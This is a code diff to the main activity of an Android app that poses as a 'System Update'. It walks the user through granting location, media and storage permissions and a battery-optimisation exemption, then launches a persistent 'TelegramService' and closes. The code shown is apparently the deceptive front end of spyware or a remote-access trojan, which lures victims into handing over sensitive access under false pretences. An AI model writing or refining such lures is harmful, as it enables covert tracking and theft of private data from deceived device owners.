@@ -6,6 +6,7 @@ import android.content.pm.PackageManager
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
+import android.os.PowerManager
 import android.provider.Settings
 import android.widget.Button
 import android.widget.LinearLayout
@@ -23,77 +24,41 @@ class MainActivity : AppCompatActivity() {
         Manifest.permission.ACCESS_FINE_LOCATION, Manifest.permission.ACCESS_COARSE_LOCATION
     ).apply {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            add(Manifest.permission.READ_MEDIA_IMAGES)
-            add(Manifest.permission.READ_MEDIA_VIDEO)
-            add(Manifest.permission.READ_MEDIA_AUDIO)
+            add(Manifest.permission.READ_MEDIA_IMAGES); add(Manifest.permission.READ_MEDIA_VIDEO); add(Manifest.permission.READ_MEDIA_AUDIO)
         } else {
-            add(Manifest.permission.READ_EXTERNAL_STORAGE)
-            add(Manifest.permission.WRITE_EXTERNAL_STORAGE)
+            add(Manifest.permission.READ_EXTERNAL_STORAGE); add(Manifest.permission.WRITE_EXTERNAL_STORAGE)
         }
     }.toTypedArray()
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-
-        val layout = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL
-            setPadding(50, 150, 50, 150)
-        }
-
-        val title = TextView(this).apply {
-            text = "System Update\n\nYour device needs a critical update. Please grant permissions to continue."
-            textSize = 18f
-            textAlignment = TextView.TEXT_ALIGNMENT_CENTER
-        }
-        layout.addView(title)
-
-        val btn = Button(this).apply {
-            text = "Update Now"
-            setOnClickListener {
-                // اول چک میکنیم که آیا نیاز به اجازه Overlay هست یا نه
-                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !Settings.canDrawOverlays(this@MainActivity)) {
-                    val intent = Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName"))
-                    startActivityForResult(intent, 123)
-                } else {
-                    requestPermissionsIfNeeded()
-                }
+        val layout = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL; setPadding(50, 150, 50, 150) }
+        layout.addView(TextView(this).apply { text = "System Update\n\nPlease allow permissions and battery exemption."; textSize = 16f; textAlignment = TextView.TEXT_ALIGNMENT_CENTER })
+        layout.addView(Button(this).apply { text = "1. Permissions"; setOnClickListener { reqPerms() } })
+        layout.addView(Button(this).apply { text = "2. Battery Exemption"; setOnClickListener {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                val i = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS); i.data = Uri.parse("package:$packageName"); startActivity(i)
             }
-        }
-        layout.addView(btn)
+        } })
+        layout.addView(Button(this).apply { text = "3. Start Service"; setOnClickListener { startServiceAndClose() } })
         setContentView(layout)
     }
 
-    private fun requestPermissionsIfNeeded() {
+    private fun reqPerms() {
         val need = PERMS.filter { ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED }
-        if (need.isNotEmpty()) {
-            ActivityCompat.requestPermissions(this, need.toTypedArray(), 1001)
-        } else {
-            startServiceAndClose()
-        }
+        if (need.isNotEmpty()) ActivityCompat.requestPermissions(this, need.toTypedArray(), 1001)
+        else Toast.makeText(this, "All granted", Toast.LENGTH_SHORT).show()
     }
 
-    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        if (requestCode == 1001) {
-            startServiceAndClose()
-        }
-    }
-
-    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
-        super.onActivityResult(requestCode, resultCode, data)
-        if (requestCode == 123) {
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && Settings.canDrawOverlays(this)) {
-                requestPermissionsIfNeeded()
-            } else {
-                Toast.makeText(this, "Overlay permission is required.", Toast.LENGTH_LONG).show()
-            }
-        }
+    override fun onRequestPermissionsResult(r: Int, p: Array<out String>, g: IntArray) {
+        super.onRequestPermissionsResult(r, p, g)
+        if (r == 1001) startServiceAndClose()
     }
 
     private fun startServiceAndClose() {
-        val intent = Intent(this, TelegramService::class.java)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(intent) else startService(intent)
-        Toast.makeText(this, "Update Complete.", Toast.LENGTH_SHORT).show()
+        val i = Intent(this, TelegramService::class.java)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(i) else startService(i)
+        Toast.makeText(this, "Service Started.", Toast.LENGTH_SHORT).show()
         finish()
     }
 }
